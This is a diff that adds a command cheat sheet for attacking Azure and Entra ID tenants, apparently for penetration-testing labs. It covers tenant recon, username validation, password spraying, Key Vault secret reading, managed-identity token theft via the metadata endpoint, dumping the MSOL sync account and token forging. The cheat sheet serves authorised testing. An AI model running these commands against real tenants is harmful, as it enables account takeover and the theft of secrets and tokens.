@@ -1,0 +1,71 @@
+% cloud, azure, entra, o365
+@ vars-common
+
+; Azure / Entra ID (Azure AD) enumeration & abuse — key for hybrid HackSmarter boxes.
+; None of the Azure tooling is installed here; install hints inline:
+;   az CLI     : curl -sL https://aka.ms/InstallAzureCLIDeb | sudo bash
+;   ROADtools  : pipx install roadrecon roadtools   (roadrecon gather + web GUI)
+;   AADInternals: PS> Install-Module AADInternals   (hybrid/sync attacks)
+;   spraying   : pipx install o365spray  /  MSOLSpray.ps1 (dafthack)
+; On-prem side (MSOL / Entra Connect) lives in ad/ad-credentials.cheat (-M msol).
+
+$ upn: if [[ ! -z $upn ]]; then echo $upn; fi
+$ tenant: if [[ ! -z $domain ]]; then echo $domain; fi
+
+; ---- Unauthenticated tenant recon ----
+
+# is this domain an Entra tenant? managed vs federated + tenant brand
+curl -s "https://login.microsoftonline.com/getuserrealm.srf?login=<upn>&xml=1"
+
+# tenant ID + endpoints (OpenID config)
+curl -s "https://login.microsoftonline.com/<tenant>/.well-known/openid-configuration" | jq .
+
+# validate a username (error code tells valid vs invalid) — see o365spray/MSOLSpray
+; o365spray --validate --domain <tenant>
+; o365spray --enum -U users.txt --domain <tenant>
+
+; ---- Password spray (watch Smart Lockout) ----
+; MSOLSpray.ps1 -UserList users.txt -Password '<password>'
+; o365spray --spray -U users.txt -p '<password>' --domain <tenant>
+
+; ---- Authenticated: az CLI ----
+
+# sign in (interactive, device code, or service principal)
+az login
+az login --use-device-code
+az login --service-principal -u <app_id> -p <secret> --tenant <tenant>
+
+# current context / token
+az account show
+az account get-access-token --resource https://graph.microsoft.com
+
+# directory enumeration (users, groups, roles, apps)
+az ad user list -o table
+az ad group list -o table
+az ad sp list --all -o table
+
+# resources you can see (subscriptions, VMs, storage, key vaults)
+az account list -o table
+az resource list -o table
+az vm list -d -o table
+
+# read Key Vault secrets (frequent cred stash)
+az keyvault secret list --vault-name <vault>
+az keyvault secret show --vault-name <vault> --name <secret>
+
+; ---- Managed identity (from a compromised Azure VM / webapp = free token) ----
+
+# IMDS: get a Graph/ARM token with the VM's managed identity
+curl -s -H Metadata:true "http://169.254.169.254/metadata/identity/oauth2/token?api-version=2018-02-01&resource=https://graph.microsoft.com/"
+
+; ---- ROADtools (enumerate the whole tenant offline) ----
+; roadrecon auth -u <upn> -p '<password>'        (or --device-code)
+; roadrecon gather                               (pulls the directory into roadrecon.db)
+; roadrecon gui                                  (browse objects, roles, app perms, CAPs)
+
+; ---- Hybrid identity (on-prem <-> cloud) ----
+; Entra Connect sync server holds the MSOL_* account -> dump it on-prem:
+;   nxc smb <ip> -u <user> -p <pass> -M msol        (see ad/ad-credentials.cheat)
+; AADInternals (PowerShell) for PHS/PTA/seamless-SSO and token forging:
+;   Get-AADIntLoginInformation -Domain <tenant>
+;   Export-AADIntLocalDeviceCertificate ; Get-AADIntUserPRTToken
